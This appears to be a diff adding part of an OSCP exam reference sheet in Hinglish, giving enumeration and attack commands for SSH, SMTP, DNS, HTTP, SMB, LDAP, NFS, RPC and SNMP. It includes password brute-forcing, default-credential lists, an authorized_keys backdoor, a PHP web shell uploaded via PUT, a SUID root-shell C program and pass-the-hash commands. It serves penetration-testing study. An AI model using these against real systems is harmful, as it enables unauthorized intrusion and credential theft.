+TERM=xterm-256color ssh -tt -i id_rsa -p 2222 user@$IP
+# Post-quantum key-exchange warning alag hai; ye is terminal error ki wajah nahi hai.
+# Agar passphrase se protected hai:
+ssh2john id_rsa &gt; id_rsa.hash
+john id_rsa.hash --wordlist=rockyou.txt
+hashcat -m 22921 id_rsa.hash rockyou.txt
+
+# ── ONLINE GUESSING — AAKHRI RAASTA ──
+# Scope + lockout policy pakki karo; sirf chhoti, evidence se bani shortlist use karo.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -l root -P "$SHORTLIST" $IP ssh -t 2 -f
+test -s "$SHORTLIST" &amp;&amp; hydra -L users.txt -P "$SHORTLIST" $IP ssh -t 2 -f
+
+# ── AAM DEFAULT CREDS ──
+# root:root | admin:admin | vagrant:vagrant   # pi:raspberry sirf Raspberry Pi ke liye hai, generic SSH default nahi
+# ubuntu:ubuntu | user:user | guest:guest
+
+# ── KAAM KE FLAGS ──
+ssh -o StrictHostKeyChecking=no user@$IP            # Host check chhod do
+ssh -o UserKnownHostsFile=/dev/null user@$IP        # known_hosts me save mat karo
+ssh user@$IP -L 8080:localhost:80                   # Local port forward
+ssh user@$IP -D 1080                                # SOCKS proxy
+ssh user@$IP -N -f -L 8080:127.0.0.1:80            # Background tunnel
+
+# ── AUTHORIZED_KEYS LIKHO (agar .ssh dir writable ho) ──
+ssh-keygen -t rsa -b 4096 -f /tmp/oscp_key -N ""
+cat /tmp/oscp_key.pub     # Ye copy karo
+# Target par:
+echo "PUBKEY" &gt;&gt; /home/user/.ssh/authorized_keys
+chmod 600 /home/user/.ssh/authorized_keys
+# Connect karo:
+ssh -i /tmp/oscp_key user@$IP
+
+# ── CVEs ──
+# OpenSSH &lt; 7.7 → User enumeration (CVE-2018-15473 — upar wala 45233.py block dekho; yahan dobara list mat karo)
+# regreSSHion CVE-2024-6387 — remote unauth RCE, OpenSSH 8.5p1–9.8p1, CVSS 8.1, 1 Jul 2024 — is section me neeche poora card hai (AAKHRI RAASTA race; is par privesc ka samay mat jalao)
+# OpenSSH 7.2p1 → Xauth injection
+searchsploit openssh 7.2
+</code></pre>
+
+<h3>CVE-2024-6387 — regreSSHion</h3>
+<p><span class="v16-ref-tier v16-ref-last">! AAKHRI RAASTA</span> <strong>ACCESS: REMOTE unauthenticated · RESULT: sambhav root RCE · RELIABILITY: race/complex</strong>. 1 Jul 2024 ko saamne aaya · CVSS 8.1. Qualys ne glibc-based Linux par 8.5p1 se lekar 9.8p1 se pehle tak ke vulnerable upstream OpenSSH ranges pehchane, distro fixes/backports ke adheen. Ise triage candidate maano, pehli line ka OSCP exploit nahi.</p>
+<p><b>REMOTE hai, Linux LPE nahi — is par privesc ka time mat jalao.</b> Ye enumeration/foothold me aata hai (remote OpenSSH RCE, glibc me race), Linux privilege-escalation sequence me nahi. Neeche wala <code>nmap</code> check Kali se chalta hai, target se nahi.</p>
+<pre class="ref-code"><code class="language-bash">ssh -V  # Kali: TUMHARE client ka version print karta hai — target-server evidence ki tarah kabhi mat use karo; server ke liye nmap -sV -p22 / banner grab use karo
+# $TARGET = test ho raha SSH host (enumeration notes se target IP):
+export TARGET='<target-ip>'
+nmap -sV -p22 "$TARGET"
+# Phir exact distro package revision / vendor patch status pakka karo.
+# Jab aasaan evidence wale raaste bache hon to race exploit par exam ka samay MAT jalao.</code></pre>
+<p>Primary: <a data-pre-exam-only href="https://www.qualys.com/regresshion-cve-2024-6387" target="_blank" rel="noopener noreferrer">https://www.qualys.com/regresshion-cve-2024-6387 ↗</a></p>
+</details>
+<details id="ref-4-3-smtp-port-25-465-587">
+<summary>📧 4.3 SMTP --- Port 25 / 465 / 587</summary>
+<p><code>[PORT:25] [PORT:465] [PORT:587] [SERVICE:SMTP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nc -nv $IP 25
+nmap -sV --script smtp-commands,smtp-open-relay,smtp-vuln-cve2010-4344 -p 25 $IP
+
+# ── USER ENUMERATION ──
+smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/Names/names.txt -t $IP
+smtp-user-enum -M EXPN -U users.txt -t $IP
+smtp-user-enum -M RCPT -U users.txt -t $IP -D $DOMAIN
+
+# Haath se:
+nc -nv $IP 25
+EHLO test
+VRFY root   # aksar disabled hota hai — 252/502 jawab user ke baare me kuch saabit nahi karta; neeche RCPT hi bharosemand test hai
+VRFY admin
+VRFY www-data
+EXPN root       # Alias expand karo — aksar disabled, VRFY wali hi chetaavni
+RCPT TO:&lt;root@$DOMAIN&gt;    # Poora address — khaali username par user hone par bhi 501/550 milta hai
+
+# ── RELAY / RECIPIENT CAPABILITY CHECK — KOI MESSAGE DELIVERY NAHI ──
+# RCPT par ruko: content bheje bina jaano server envelope accept karta hai ya nahi.
+swaks --server "$IP" --from "probe@${DOMAIN:-example.com}" --to "probe@${DOMAIN:-example.com}" --quit-after RCPT   # agar $DOMAIN khaali ho to banner/cert se domain use karo — akela probe@ RCPT se pehle reject ho jata hai
+
+# ── RELAY TEST ──
+nmap --script smtp-open-relay $IP -p25
+# Agar relay khula hai to capability record karo. Use sirf tab karo jab wo seedha in-scope objective ko support kare aur maujooda exam rules exact action ki ijaazat dein.
+</code></pre>
+</details>
+<details id="ref-4-4-dns-port-53">
+<summary>🌐 4.4 DNS --- Port 53</summary>
+<p><code>[PORT:53] [SERVICE:DNS]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── BASIC QUERIES ──
+dig @$IP domain.com
+for t in A MX TXT NS SOA; do dig @$IP domain.com $t; done   # ANY zyadatar servers par refused/blocked hai aur deprecated hai — refused ANY kuch saabit nahi karta
+nslookup domain.com $IP
+
+# ── ZONE TRANSFER (bhaari info dump — HAMESHA try karo) ──
+dig axfr @$IP domain.com
+# Zone = cert/banner wala domain (SOA jawab ka 1st field NS naam hai, zone nahi) — use dig SOA se mat nikalo.
+# dnsrecon:
+dnsrecon -d domain.com -t axfr -n $IP
+# Agar zone transfer kaam kare — mile hue SAARE hosts /etc/hosts me jodo
+
+# ── REVERSE DNS ──
+dig -x $IP @$IP
+nmap -R -sL $SCOPE_CIDR    # Sirf exact in-scope CIDR ka reverse lookup karo (SCOPE_CIDR §2.1 me Exam Control Panel se define hai — CIDR ka andaza kabhi mat lagao)
+
+# ── SUBDOMAIN BRUTE FORCE ──
+dnsrecon -d domain.com -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t brt -n $IP
+gobuster dns -d domain.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r $IP:53
+fierce --domain domain.com --dns-servers $IP
+amass enum -d domain.com -r $IP
+
+# ── DNSSEC ──
+dig @$IP domain.com DNSKEY
+dig @$IP domain.com DS
+
+# ── TIPS ──
+# TCP par DNS = zone transfer
+# UDP par DNS = normal queries
+# Agar port 53 TCP khula hai → zone transfer shayad mumkin hai
+# Hamesha try karo: dig axfr — sabse bura REFUSED milega
+# Mile hue hosts → /etc/hosts me jodo → web enum dobara chalao
+</code></pre>
+</details>
+<details id="ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">
+<summary>🌍 4.5 HTTP / HTTPS --- Ports 80, 443, 8080, 8443, 8000, 8888</summary>
+<p><code>[WEB:ENUM] [PORT:80] [PORT:443] [VHOST]</code></p>
+<p><strong>Har HTTP/HTTPS service pakki karne ke baad Nikto chalao.</strong> Ye asal scheme, port, aur virtual host ke liye karo (har open port par andhe tareeke se nahi). Ye noisy scanner hai; har finding manually validate karo. Har target/port ke liye alag scan files use karo.</p>
+<pre class="ref-code"><code class="language-bash">
+# __ Nginx _________________
+https://github.com/DepthFirstDisclosures/Nginx-Rift
+
+# ── SHURUAATI FINGERPRINT: ASLI PAKKA WEB URL SET KARO ──
+mkdir -p scans/web
+WEB_URL="http://$IP:80"    # IS web service ke liye pakka scheme, port aur vhost set karo
+whatweb "$WEB_URL" -a 3
+curl -I "$WEB_URL"         # Headers (Server, X-Powered-By, vagera)
+curl -sL "$WEB_URL" | head -100
+
+# ── NIKTO: HAR PAKKI HTTP(S) SERVICE PAR CHALAO ──
+nikto -h "$WEB_URL" -output scans/web/nikto-80.txt -Format txt
+# HTTPS example (alag save karo):
+# HTTPS ke liye WEB_URL="https://$IP:443" set karo (ya pakka HTTPS vhost), phir chalao:
+# nikto -h "$WEB_URL" -output scans/web/nikto-443.txt -Format txt
+# Agar virtual-host routing ko chahiye to WEB_URL hostname par set karo.
+
+# ── CONTENT DISCOVERY COMBO (zaroorat ke hisaab se chalao) ──
+# Gobuster — tez, bharosemand
+# agar raft se kuch na mile to /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt try karo
+gobuster dir -u "$WEB_URL" \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt \
+  -x php,html,txt,asp,aspx,jsp,py,rb,bak,old,zip,gz,sql,json,xml,config \
+  -t 50 -o scans/web/gobuster.txt
+
+# Feroxbuster — recursive (/admin/login, /api/v1/users vagera dhoondhta hai)
+feroxbuster -u "$WEB_URL" \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt \
+  -x php,html,txt,asp,aspx -t 50 --depth 3 -o scans/web/ferox.txt
+
+# FFUF — parameter fuzzing ke liye sabse achha
+# Pehle baseline: 404 size naapo, phir usi par filter karo (warna har wordlist entry "hit" hai):
+BASE404=$(curl -so /dev/null -w '%{size_download}' "$WEB_URL/does-not-exist-12345"); CODE404=$(curl -so /dev/null -w '%{http_code}' "$WEB_URL/does-not-exist-12345")   # agar CODE404 200 hai (SPA/custom 404 page), to size par -fs MAT use karo — ye har asli page filter kar deta hai; -fw/-fl ya haath se review use karo
+ffuf -u "$WEB_URL/FUZZ" \
+  -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+  -mc 200,301,302,401,403 -fs "$BASE404" \
+  -o scans/web/ffuf.txt -of md
+
+# Nikto upar chala; uske findings haath ke web checks ke saath review karo.
+
+# ── HAATH KE CHECKS (ye haath se karo!) ──
+# Hamesha check karne wale zaroori paths:
+curl -s "$WEB_URL/robots.txt"
+curl -s "$WEB_URL/sitemap.xml"
+curl -s "$WEB_URL/.git/HEAD"            # Exposed git repo! — source download karne se pehle 03 §6.1A dekho
+curl -s "$WEB_URL/.git/config"   # wahi niyam — 03 §6.1A
+# Niyam note: exposed source local reconstruct/download mat karo, jab tak is target ko
+# compromise karne ke liye zaroori na ho; objective ke baad local copy delete kar do.
+curl -s "$WEB_URL/.env"                 # Environment vars
+curl -s "$WEB_URL/config.php"
+curl -s "$WEB_URL/phpinfo.php"          # PHP configuration / environment disclosure (sirf padho — copy save mat karo; neeche phpinfo checklist dekho)
+
+# ── AGAR PHPINFO EXPOSED HAI: YE CHECKLIST PADHO ──
+# VERSION / BUILD
+# [ ] PHP version: exact version + OS/package revision ke liye CVEs dhoondho.
+# [ ] Server API: Apache module, CGI/FastCGI, vagera (execution context badalta hai).
+# [ ] Build date, compiler, OS aur architecture (32/64-bit).
+# [ ] Kisi version ko vulnerable maan-ne se pehle vendor/distro backports pakke karo.
+#
+# KHATARNAAK / INTERESTING CONFIGURATION
+# [ ] disable_functions: note karo exec, shell_exec, system, passthru,
+#     proc_open, popen, vagera disabled hain ya nahi. Khaali hona RCE ka saboot NAHI hai;
+#     tumhe ab bhi executable primitive chahiye, jaise command injection,
+#     vulnerable upload, ya sahi file inclusion.
+# [ ] allow_url_include: On compatible include() path me remote URL inclusion
+#     chalu kar sakta hai. Akele allow_url_fopen: On LFI ko RFI nahi banata.
+# [ ] open_basedir: allowed filesystem paths note karo; khaali/unset ka matlab hai koi
+#     open_basedir restriction nahi hai (doosri OS permissions ab bhi lagti hain).
+# [ ] display_errors: On filesystem paths, stack traces aur
+#     application ke andar ki baatein dikha sakta hai. expose_php: On headers me PHP dikha sakta hai.
+# [ ] register_globals / magic_quotes_gpc: legacy settings (PHP 5.4 me
+#     hatayi gayin); sirf bahut purane runtimes par kaam ki, modern PHP par nahi.
+#
+# PATHS / FILESYSTEM / INCLUDE CONTEXT
+# [ ] DOCUMENT_ROOT, SCRIPT_FILENAME, PATH_TRANSLATED.
+# [ ] upload_tmp_dir, session.save_path aur kya wo jagahen
+#     web-server user ke liye writable hain (maan mat lo ki hain).
+# [ ] extension_dir aur har custom include_path entry.
+# [ ] Mile hue paths ko LFI parameters aur upload jagahon se milao.
+#
+# MODULES / LIBRARY VERSIONS
+# [ ] Loaded extensions note karo: mysqli, pdo_mysql, curl, gd, ldap, vagera.
+# [ ] Linked library versions ke liye cURL aur OpenSSL sections check karo.
+# [ ] CVE research ke liye exact runtime + linked-library versions use karo.
+#
+# ENVIRONMENT / SERVER / SESSION
+# [ ] Usernames, hostnames, internal paths, virtual hosts aur
+#     interesting HTTP_* values ke liye Environment aur _SERVER values dekho.
+# [ ] SERVER_SOFTWARE, HTTP_HOST, DOCUMENT_ROOT aur SCRIPT_NAME note karo.
+# [ ] session.save_path permissions aur session configuration check karo.
+# [ ] session.upload_progress temporary session data bana sakta hai; ye
+#     akele RCE NAHI hai. Use sirf pakke LFI/read primitive, writable session
+#     storage aur target-specific race/poisoning haalat ke saath socho.
+#
+# AAGE KA FAISLA KARNE KA RAASTA
+# [ ] phpinfo paths/settings ko pakke LFI, upload ya application
+#     include mechanism se jodo; ek samay par ek evidence wala raasta test karo.
+# [ ] Agar PHP version purana hai to PoC try karne se pehle exact CVE
+#     prerequisites aur patch status pakka karo. Searchsploit references dhoondhne me madad kar sakta hai:
+#       searchsploit php <version>
+# [ ] phpinfo ko sensitive information disclosure maano. Copy ya exposed
+#     test page peeche mat chhodo; sirf authorized ho tab report/remove karo.
+# JALDI PRIORITY: PHP version + disable_functions + DOCUMENT_ROOT +
+# upload_tmp_dir + session.save_path + allow_url_include.
+curl -s "$WEB_URL/wp-config.php"
+curl -s "$WEB_URL/web.config"
+curl -s "$WEB_URL/.htaccess"
+curl -s "$WEB_URL/backup.zip"
+curl -s "$WEB_URL/admin/"
+curl -s "$WEB_URL/api/"
+curl -s "$WEB_URL/swagger.json"         # API docs
+curl -s "$WEB_URL/api/swagger.json"
+curl -s "$WEB_URL/server-status"        # Apache status
+
+# ── VHOST / SUBDOMAIN DHOONDHNA ──
+# Agar domain naam pata hai:
+gobuster vhost -u "$WEB_URL" --domain "$DOMAIN" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
+BASE=$(curl -so /dev/null -w '%{size_download}' "$WEB_URL/")
+test -n "$BASE" || echo "WARNING: baseline empty (host down / wrong vhost?) — fix the URL before fuzzing"
+ffuf -u "$WEB_URL/" -H "Host: FUZZ.$DOMAIN" \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
+  -fs "$BASE"    # Default response size se filter karo (agar baseline 0 hai to -fs 0 kuch filter nahi karta — URL dobara check karo)
+
+# ── HTTPS KE LIYE KHAAS ──
+# Hostnames/emails ke liye certificate check karo
+openssl s_client -connect $IP:443 -servername "$DOMAIN" &lt;/dev/null 2&gt;/dev/null | openssl x509 -noout -text | grep -E "DNS:|Subject:"   # -servername: bina SNI tum default vhost ka cert padhte ho
+# SSL kamzoriyan:
+nmap --script ssl-enum-ciphers,ssl-heartbleed,ssl-poodle -p 443 $IP
+# sslscan / testssl.sh stock Kali par NAHI hain — exam se pehle install karo, ya upar wali nmap ssl-enum-ciphers line use karo:
+#   sudo apt install sslscan
+#   git clone https://github.com/drwetter/testssl.sh.git   # phir ./testssl.sh/testssl.sh $IP
+sslscan $IP:443
+testssl.sh $IP
+
+# ── PARAMETER FUZZING ──
+# Page par chhupe parameters dhoondho
+BASE_PARAM=$(curl -so /dev/null -w '%{size_download}' "$WEB_URL/page.php")
+test -n "$BASE_PARAM" || echo "WARNING: baseline empty — fix the URL before fuzzing"
+ffuf -u "$WEB_URL/page.php?FUZZ=test" \
+  -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt \
+  -fs "$BASE_PARAM"
+
+# ── HTTP METHODS ──
+curl -X OPTIONS "$WEB_URL/" -v
+# Agar PUT allowed hai:
+curl -X PUT "$WEB_URL/shell.php" -d "&lt;?php system(\$_GET['cmd']); ?&gt;"
+# Agar TRACE allowed hai → Cross-Site Tracing mumkin hai
+
+# ── DEFAULT CREDENTIALS TABLE ──
+# Har web app par ye hamesha check karo:
+# Tomcat:        admin:admin | tomcat:tomcat | admin:tomcat | tomcat:s3cr3t | admin:s3cr3t | admin:password | tomcat:password | admin:manager   # canonical list — 03 §6.10 me bhi wahi hai
+# Jenkins:       admin:admin | admin:(khaali)
+# phpMyAdmin:    root:(khaali) | root:root | root:toor
+# Nagios:        nagiosadmin:nagios
+# Grafana:       admin:admin
+# Kibana:        elastic:changeme
+# Splunk:        admin:changeme
+# WebLogic:      weblogic:weblogic | weblogic:welcome1
+# JBoss:         admin:admin
+# Glassfish:     admin:adminadmin
+# Roundcube:     admin:admin
+# Zabbix:        Admin:zabbix
+# Cacti:         admin:admin
+# OpenVPN AS:    admin:admin
+# Plex:          admin:admin
+# Netdata:       (default me koi auth nahi)
+# Home Assistant:(default me koi pass nahi)
+
+# ── TECHNOLOGY KE HISAAB SE PATHS ──
+# WordPress:  /wp-login.php /wp-admin /wp-json/wp/v2/users /xmlrpc.php
+# Drupal:     /user/login /node/add /admin/config
+# Joomla:     /administrator /configuration.php.bak
+# WordPress / Joomla / Drupal: PHP2Shell 2026 PHP RUNTIME ki baat hai,
+# CMS version ki nahi. Zaroori LFI/session/deserialization gates ke liye section 6.9A dekho.
+# Laravel:    /.env /storage/logs/laravel.log
+# Rails:      /rails/info/properties /rails/info/routes
+# Django:     /admin /static/admin
+# Node/Express: /api/ /__express/ 
+# Spring:     /actuator /actuator/env /actuator/heapdump /h2-console
+# Struts:     *.action *.do
+</code></pre>
+</details>
+<details id="ref-4-6-smb-ports-139-445">
+<summary>🖥️ 4.6 SMB --- Ports 139, 445</summary>
+<p><code>[PORT:445] [PORT:139] [SERVICE:SMB]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nmap -sV -p139,445 $IP
+nmap --script smb-os-discovery,smb-security-mode,smb2-security-mode -p445 $IP
+nxc smb $IP   # OS, hostname, domain, SMB signing status dikhata hai
+
+# ── NULL SESSION / ANONYMOUS ──
+smbclient -L //$IP -N                     # Shares list karo (bina auth)
+smbmap -H $IP                             # Shares map karo
+# Null form: -N (smbclient) = -u '' -p '' (nxc/smbmap) — agar ek form fail ho to anonymous disabled maan-ne se pehle doosra try karo
+smbmap -H $IP -u '' -p ''                 # Saaf null
+smbmap -H $IP -u 'guest' -p ''
+nxc smb $IP --shares -u '' -p ''
+nxc smb $IP --shares -u 'guest' -p ''
+
+# ── SHARES SE CONNECT KARO ──
+smbclient //$IP/SHARE -N
+smbclient "//$IP/SHARE" -U "user"           # password prompt
+smbclient "//$IP/SHARE" -U "domain\\user"   # password prompt
+# smbclient ke andar — kuch nikaalne se pehle remotely enumerate karo:
+smb: \&gt; ls              # Maujooda directory list karo
+smb: \&gt; recurse ON      # Aage ke ls recursive karo (sirf listing)
+smb: \&gt; ls              # Bina bulk nikaale naam/paths dekho
+smb: \&gt; get NECESSARY_FILE   # SIRF agar ye exact file target compromise karne ke liye zaroori ho
+smb: \&gt; put shell.asp   # Sirf tab upload karo jab tumhara attack path use sahi thahraye
+
+# Bina interaction recursive LISTING (bulk mget nahi):
+smbclient //$IP/SHARE -N -c 'recurse;ls'
+# Agar ek exact remote artifact zaroori hai to sirf wahi path nikalo aur objective
+# ke baad local copy delete kar do. Poora share mirror/mget mat karo.
+
+# ── POORI ENUMERATION ──
+mkdir -p scans/smb   # zaroori hai: is directory ke bina tee/-oA fail hote hain
+# Default: sirf enum4linux-ng (neeche wala legacy enum4linux -a run fallback hai — dono ek ke baad ek mat chalao).
+enum4linux-ng $IP -A -oA scans/smb/enum4linux-ng 2&gt;/dev/null
+# Fallback sirf agar enum4linux-ng na mile:
+# enum4linux -a $IP 2&gt;/dev/null | tee scans/smb/enum4linux.txt
+
+# nxc poora sweep
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --shares
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --sessions
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --groups
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --computers
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --loggedon-users
+nxc smb $IP -u "$AUTH_USER" -p "$AUTH_PASS" --disks
+nxc smb $IP -u '' -p '' --rid-brute
+
+
+# ── VULNERABILITY CHECKS ──
+nmap -Pn -n -p445 --script smb-protocols,smb2-security-mode,smb2-time,smb-os-discovery $IP
+# Phir EK exact smb-vuln-* check sirf tab chalao jab SMB/OS evidence us khaas andaze ko sahi thahraye.
+
+# EternalBlue (MS17-010) haath se check:
+python3 checker.py $IP    # Exploit repo se
+
+# ── SMB SE PASS THE HASH ──
+nxc smb $IP -u user -H NTLMHASH
+nxc smb $IP -u Administrator -H HASH --sam
+smbclient //$IP/SHARE -U user --pw-nt-hash NTLMHASH
+
+# ── TIPS ──
+# Hamesha dhoondho:
+#   - .txt .doc .xlsx .conf files me passwords
+#   - doosre user ki tarah chalne wale scripts (scheduled tasks check karo)
+#   - writable shares → shell upload karo → execution vector dhoondho
+#   - .ini files (autorun.ini connect par execute ho sakta hai)
+#   - Sysvol/NETLOGON → Group Policy → GPP passwords (cpassword)
+# GPP password decrypt karo:
+gpp-decrypt "ENCRYPTEDPASSWORD"
+# Ya: smbclient "//$DC/SYSVOL" -U "$DOMAIN/$AUTH_USER" -c 'recurse; ls Policies/*/MACHINE/Preferences/Groups/Groups.xml'   # ya nxc … -M gpp_password (09 §19.3 dekho)
+</code></pre>
+</details>
+<details id="ref-4-7-ldap-ports-389-636-3268-3269">
+<summary>📒 4.7 LDAP --- Ports 389, 636, 3268, 3269</summary>
+<p><code>[AD:LDAP] [PORT:389] [PORT:636]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── ANONYMOUS BIND ──
+mkdir -p scans/ldap   # zaroori hai: iske bina neeche wala anon_dump.txt redirect fail hota hai
+# $DOMAIN se asli base DN nikalo (jaise domain.local -&gt; dc=domain,dc=local):
+BASE_DN=$(echo "$DOMAIN" | awk -F. '{for(i=1;i&lt;=NF;i++) printf "%sdc=%s", (i&gt;1?",":""), $i}')   # ya: ldapsearch -b "" -s base namingContexts
+ldapsearch -x -H ldap://$IP -b "" -s base
+ldapsearch -x -H ldap://$IP -b "$BASE_DN"
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=*)" &gt; scans/ldap/anon_dump.txt
+
+# ── AUTHENTICATED ──
+ldapsearch -x -H ldap://$IP -D "$AUTH_USER@$DOMAIN" -W -b "$BASE_DN"   # pehle AD form
+# Sirf OpenLDAP (AD nahi): -D "cn=$AUTH_USER,$BASE_DN"
+ldapsearch -x -H ldap://$IP -D "domain\\user" -W -b "$BASE_DN" "(objectClass=user)"
+
+# ── KAAM KI LDAP QUERIES ──
+# Saare users:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" sAMAccountName
+# Saare computers:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=computer)" name
+# Saare groups:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=group)" name cn
+# Admin users:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(adminCount=1)" sAMAccountName
+# Password policy:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=domain)" pwdProperties
+# SPN wale users (Kerberoastable):
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(servicePrincipalName=*)" sAMAccountName servicePrincipalName
+# AS-REP Roastable (koi preauth nahi):
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(userAccountControl:1.2.840.113556.1.4.803:=4194304)" sAMAccountName
+# Descriptions (aksar passwords hote hain!):
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" description sAMAccountName | grep -A1 "description:"
+
+# ── LDAPDOMAINDUMP ──
+ldapdomaindump -u "$DOMAIN\$AUTH_USER" -p "$AUTH_PASS" $IP -o loot/ldap/
+# Saare objects ki HTML/JSON/grep karne layak files banata hai
+
+# ── TIPS ──
+# Port 3268 = Global Catalog (LDAP) — aksar zyada data
+# Port 3269 = SSL par Global Catalog
+# Description field hamesha check karo — admins yahan passwords chhodte hain
+# Kisi bhi attribute me "password" check karo:
+ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" | grep -i pass
+</code></pre>
+</details>
+<details id="ref-4-8-nfs-port-2049">
+<summary>📂 4.8 NFS --- Port 2049</summary>
+<p><code>[LINUX:NFS] [PORT:2049]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── ENUMERATION ──
+showmount -e $IP
+nmap --script nfs-ls,nfs-showmount,nfs-statfs -p2049 $IP
+rpcinfo -p $IP | grep nfs
+
+# ── MOUNT ──
+sudo mkdir -p /mnt/nfs
+sudo mount -t nfs "$IP:&lt;export-from-showmount&gt;" /mnt/nfs -o nolock   # &lt;export&gt; ko upar showmount -e ke asli export se badlo — /share placeholder hai
+sudo mount -t nfs4 "$IP:&lt;export-from-showmount&gt;" /mnt/nfs   # NFSv4
+ls -la /mnt/nfs                     # Permissions check karo
+
+# ── NO_ROOT_SQUASH EXPLOIT ──
+# /etc/exports check karo — SIRF target par shell milne ke baad (ye file TARGET par hai, Kali par nahi):
+cat /etc/exports     # no_root_squash dhoondho — bina shell, mount behaviour se no_root_squash ka andaza lagao
+# Agar maujood hai:
+cp /bin/bash /mnt/nfs/bash
+chmod +s /mnt/nfs/bash   # SUID set karo
+# Target par — export ke ANDAR wala path (jaise /share/bash), Kali ka /mnt/nfs NAHI:
+&lt;export-path-on-target&gt;/bash -p   # Root deta hai
+
+# Doosra tareeka — SUID shell banao:
+# Attacker par:
+cat &gt; /tmp/suid.c &lt;&lt; 'EOF'
+#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+int main() { setuid(0); setgid(0); system("/bin/bash"); return 0; }
+EOF
+gcc /tmp/suid.c -o /mnt/nfs/suid
+chmod +s /mnt/nfs/suid
+# Target par: /tmp/suid
+
+# ── UID IMPERSONATION ──
+# Agar files UID 1001 ki hain aur tum unhe padh nahi sakte:
+# Apni Kali par wahi UID wala user banao:
+useradd -u 1001 tempuser
+su tempuser
+cat /mnt/nfs/sensitive_file
+</code></pre>
+</details>
+<details id="ref-4-9-rpc-ports-111-135">
+<summary>🔌 4.9 RPC --- Ports 111, 135</summary>
+<p><code>[PORT:111] [PORT:135] [SERVICE:RPC]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── RPCBIND (111) ──
+rpcinfo -p $IP
+nmap --script rpcinfo -p111 $IP
+
+# ── RPCCLIENT (135) ──
+rpcclient -U "" -N $IP         # Null session
+# Gate: modern Windows (RestrictAnonymous=1, Server 2003 SP1 se default) anonymous
+# SAM enumeration rokta hai — agar null session fail ho to neeche authenticated form se dobara chalao,
+# "koi users nahi hain" maan-ne se pehle.
+rpcclient -U "$AUTH_USER" "$IP"  # password prompt
+
+# Kaam ke rpcclient commands:
+rpcclient&gt; srvinfo               # Server info
+rpcclient&gt; enumdomains           # Domains list karo
+rpcclient&gt; querydominfo          # Domain info
+rpcclient&gt; enumdomusers          # Users list karo
+rpcclient&gt; enumdomgroups         # Groups list karo
+rpcclient&gt; queryuser 0x1f4       # User details (RID hex me)
+rpcclient&gt; getdompwinfo          # Password policy
+rpcclient&gt; enumalsgroups domain  # Alias groups
+rpcclient&gt; lookupnames user      # User ka SID nikalo
+rpcclient&gt; lookupsids S-1-5-21-&lt;a&gt;-&lt;b&gt;-&lt;c&gt;-1000   # SID ka username nikalo — domain SID upar querydominfo / enumdomusers se, literal xxx nahi
+
+# ── RID CYCLING (users enumerate karo) ──
+# Default: nxc --rid-brute (ek session, seconds) — pehle ye use karo:
+nxc smb $IP -u '' -p '' --rid-brute
+# Sirf fallback (dheema: ~700 ek-ke-baad-ek rpcclient calls, ~1s har ek = 10+ min, koi progress output nahi):
+# for i in $(seq 500 1200); do
+#   rpcclient -U "" -N $IP -c "queryuser $(printf '0x%x' $i)" 2&gt;/dev/null | grep -i "user name"
+# done
+
+
+# ── MSRPC KHAAS ATTACKS ──
+# PrintNightmare check:
+nmap --script msrpc-enum $IP
+impacket-rpcdump $IP | grep -i print
+</code></pre>
+</details>
+<details id="ref-4-10-snmp-port-161-udp">
+<summary>📡 4.10 SNMP --- Port 161 UDP</summary>
+<p><code>[PORT:161] [SERVICE:SNMP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── COMMUNITY STRING BRUTEFORCE ──
+onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt $IP
+onesixtyone -c /usr/share/wordlists/metasploit/snmp_default_pass.txt $IP
+# Ya nmap se:
+nmap -sU -p161 --script snmp-brute $IP
+
+# ── SNMPWALK (sab kuch dump karo) ──
+mkdir -p scans/snmp   # zaroori hai: iske bina neeche wale redirects fail hote hain
+# Upar brute-force se mili community string use karo (dikhaya default "public" hai):
+COMMUNITY=public
+snmpwalk -c "$COMMUNITY" -v1 $IP &gt; scans/snmp/full.txt 2&gt;/dev/null
+snmpwalk -c "$COMMUNITY" -v2c $IP &gt; scans/snmp/full_v2.txt 2&gt;/dev/null
+
+# ── TARGETED OID QUERIES ──
+# Chal rahe processes (SONE KI KHAAN — service naam/paths/args dikhata hai):
+snmpwalk -c "$COMMUNITY" -v1 $IP 1.3.6.1.2.1.25.4.2.1.2
